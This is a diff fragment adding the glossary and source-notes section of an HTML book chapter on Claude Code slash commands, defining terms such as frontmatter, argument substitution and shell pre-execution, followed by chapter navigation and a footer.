+  <h2><span class="hn">12</span>Glossary &amp; source notes <span class="lvl l1">Foundations</span></h2>
+  <dl class="gloss">
+    <dt>Slash command</dt><dd>A named, parameterized prompt template, invoked by the user (and optionally the model).</dd>
+    <dt>Frontmatter</dt><dd>YAML metadata at the top of a Markdown file (description, tools, model, flags).</dd>
+    <dt>Argument substitution</dt><dd>Replacing <code>$ARGUMENTS</code>, <code>$N</code>, or named placeholders with invocation arguments.</dd>
+    <dt>Shell pre-execution</dt><dd>Running commands embedded in a template before the model sees it, inserting their output.</dd>
+    <dt>Output style</dt><dd>A system-prompt overlay that changes response shape for a session, not capability.</dd>
+    <dt>Invocation control</dt><dd>Whether a command or skill may be triggered by the user, the model, or both.</dd>
+    <dt>Namespace</dt><dd>A prefix (directory or plugin name) that prevents command collisions.</dd>
+  </dl>
+  <div class="note errata">
+    <span class="h">Source notes</span>
+    <p>The curriculum lists no papers for 2.2. The mechanics here come from Claude Code's slash-command, skills, and output-style documentation, read 2026-10-15. One update to the curriculum: it treats commands and skills as distinct file types to migrate between. Claude Code has since unified them, and the chapter teaches the boundary as a loading and invocation policy. The argument-ordering defense against shell injection in Section 06 and the lab is this book's recommendation.</p>
+  </div>
+</section>
+
+<nav class="pager" aria-label="Chapter navigation">
+  <a href="2-1-hooks.html"><span>← Previous</span>2.1 Hooks</a>
+  <a class="next" href="2-3-skills.html"><span>Next →</span>2.3 Skills</a>
+</nav>
+<footer class="book"><p>Agent Harness Engineering — a book built from the course curriculum. Chapter 2.2 · Part II · The Extension Surface.</p></footer>
+</main>
+</div>
+</body>
+</html>
